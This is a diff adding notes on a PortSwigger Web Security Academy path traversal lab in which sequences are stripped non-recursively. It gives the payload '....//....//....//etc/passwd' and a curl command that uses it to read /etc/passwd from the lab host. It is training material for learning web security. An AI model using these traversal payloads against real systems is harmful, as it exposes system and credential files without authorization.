@@ -52,3 +52,21 @@
     5. To view "errors" do, `curl "https://uuid.web-security-academy.net/image?filename=/etc/passwd"`
 
 </details>
+
+<details>
+<summary>
+
+### Practitioner [lab](https://portswigger.net/web-security/file-path-traversal/lab-sequences-stripped-non-recursively):<br>File path traversal, traversal sequences stripped non-recursively
+
+</summary>
+
+***This lab contains a [path traversal](https://portswigger.net/web-security/file-path-traversal) vulnerability in the display of product images.<br> The application strips path traversal sequences from the user-supplied filename before using it.<br>To solve the lab, retrieve the contents of the `/etc/passwd` file.*** 
+
+- Solution
+
+    1. Launch lab and Inspect the requests made. Notice parameters like `/image?filename=36.jpg` found in `mitmproxy`.
+    3. Change it to `image?filename=....//....//....//etc/passwd`.
+    4. Firefox displays an error: *`The image "https://uuid.web-security-academy.net/image?filename=/etc/passwd" cannot be displayed because it contains errors.`*
+    5. To view "errors" do, `curl "https://uuid.web-security-academy.net/image?filename=....//....//....//etc/passwd"`
+
+</details>
